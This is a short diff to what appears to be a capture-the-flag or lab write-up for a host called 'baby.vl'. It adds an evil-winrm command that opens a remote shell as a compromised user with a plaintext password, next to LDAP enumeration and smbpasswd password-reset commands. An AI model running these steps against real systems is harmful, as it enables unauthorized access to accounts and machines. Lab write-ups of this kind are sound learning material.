@@ -24,6 +24,11 @@ windapsearch -m custom --dc 10.129.234.71 --port 389 --filter "(objectClass=*)" 
 
 ### Compromise users
 ```
+# Connect using WinRM
+evil-winrm -i baby.vl -u caroline.robinson -p NewPass123
+```
+
+```
 # Password reset
 smbpasswd -U BABY/caroline.robinson -r baby.vl
 ```
